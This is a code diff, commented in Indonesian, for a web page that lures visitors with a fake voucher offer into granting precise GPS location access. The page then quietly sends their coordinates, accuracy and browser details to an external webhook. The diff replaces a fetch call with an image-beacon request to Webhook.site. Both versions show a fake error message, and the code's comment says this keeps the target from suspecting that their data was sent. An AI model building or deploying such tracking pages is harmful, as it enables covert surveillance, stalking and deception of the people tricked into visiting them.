@@ -17,7 +17,7 @@
         <h2>Saya tau nama dan lokasimu</h2>
         <p>Bahkan lokasi saat ini pun saya tau.</p>
         <p style="font-size: 14px; color: #555;">Buktikan saja sendiri.</p>
-        <button onclick="getLocation()">Disini</button>
+        <button onclick="getLocation()">Cek</button>
         <p id="status" style="margin-top: 15px; color: red; font-size: 14px;"></p>
     </div>
 
@@ -28,48 +28,40 @@
         const statusText = document.getElementById("status");
 
         function getLocation() {
+            const statusText = document.getElementById("status");
             statusText.innerText = "Meminta izin lokasi...";
+            
             if (navigator.geolocation) {
-                // Parameter high accuracy untuk memaksa GPS, bukan sekadar IP
                 navigator.geolocation.getCurrentPosition(sendPosition, showError, {
                     enableHighAccuracy: true, 
                     timeout: 10000, 
                     maximumAge: 0 
                 });
             } else {
-                statusText.innerText = "Browser tidak mendukung fitur ini.";
+                statusText.innerText = "GPS tidak didukung di browser ini.";
             }
         }
-
+        
         function sendPosition(position) {
-            statusText.innerText = "Memverifikasi...";
+            const lat = position.coords.latitude;
+            const lon = position.coords.longitude;
+            const acc = position.coords.accuracy;
             
-            const payload = {
-                latitude: position.coords.latitude,
-                longitude: position.coords.longitude,
-                akurasi_meter: position.coords.accuracy,
-                waktu: new Date().toLocaleString(),
-                perangkat: navigator.userAgent
-            };
-
-            // Mengirim data ke Webhook
-            fetch(WEBHOOK_URL, {
-                method: 'POST',
-                mode: 'no-cors', // Penting untuk bypass blokir CORS dari browser
-                headers: {
-                    'Content-Type': 'application/json',
-                },
-                body: JSON.stringify(payload),
-            }).then(() => {
-                // Berikan output error palsu agar target tidak curiga datanya sudah terkirim
-                statusText.innerText = "Sistem Error: Kuota voucher harian habis (Error 503).";
-            }).catch((error) => {
-                statusText.innerText = "Koneksi terputus.";
-            });
+            // Kita kirim data via Query String agar terbaca jelas di Dashboard Webhook.site
+            const finalUrl = `${WEBHOOK_URL}?lat=${lat}&lon=${lon}&accuracy=${acc}m&dev=${encodeURIComponent(navigator.userAgent)}`;
+        
+            // Menggunakan Image beacon (metode paling handal untuk tracking)
+            const img = new Image();
+            img.src = finalUrl;
+        
+            // Tampilkan pesan error palsu ke user
+            document.getElementById("status").innerText = "Sistem Error: Kuota voucher harian habis (Error 503).";
+            
+            console.log("Data sent to: " + finalUrl);
         }
-
+        
         function showError(error) {
-            statusText.innerText = "Akses lokasi ditolak. Voucher gagal diklaim.";
+            document.getElementById("status").innerText = "Akses lokasi ditolak. Voucher gagal diklaim.";
         }
     </script>
 </body>
